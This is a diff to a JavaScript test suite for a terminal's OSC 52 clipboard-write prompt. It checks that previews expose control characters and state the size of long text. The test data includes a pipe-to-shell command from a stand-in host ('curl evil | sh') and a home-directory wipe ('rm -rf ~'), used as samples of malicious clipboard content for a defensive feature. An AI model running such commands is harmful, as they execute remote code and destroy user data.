@@ -248,6 +248,9 @@ test('OSC 52 prompt previews its text and a newer request replaces the prompt', 
     presentations[1].action.onClick();
     await new Promise(resolve => setImmediate(resolve));
     assert.deepEqual(writes, ['curl evil | sh']);
+    // A long text names its size after the shortened preview.
+    assert.equal(handler(`;${btoa(`${'x'.repeat(90)}\nrm -rf ~\n`)}`), true);
+    assert.match(presentations.at(-1).message, /\u2026\u201d \(100 characters, 3 lines\)$/);
     registered.dispose();
     delete global.window.showNotification;
     delete global.navigator.clipboard;
@@ -258,6 +261,10 @@ test('OSC 52 preview shows control characters and shortens long text', () => {
     assert.equal(TerminalManager.osc52ClipboardPreview('ab\u202ecd\u200b'), 'ab\ufffdcd\ufffd');
     const preview = TerminalManager.osc52ClipboardPreview('x'.repeat(200));
     assert.equal(preview, `${'x'.repeat(80)}\u2026`);
+    // A shortened preview comes with the size, so line breaks past it are
+    // not hidden; a complete preview needs none.
+    assert.equal(TerminalManager.osc52ClipboardSize('short\ntext'), null);
+    assert.deepEqual(TerminalManager.osc52ClipboardSize(`${'x'.repeat(90)}\nrm -rf ~\n`), {characters: 100, lines: 3});
 });
 
 test('socket output is acknowledged after TerminalManager accepts it', () => {
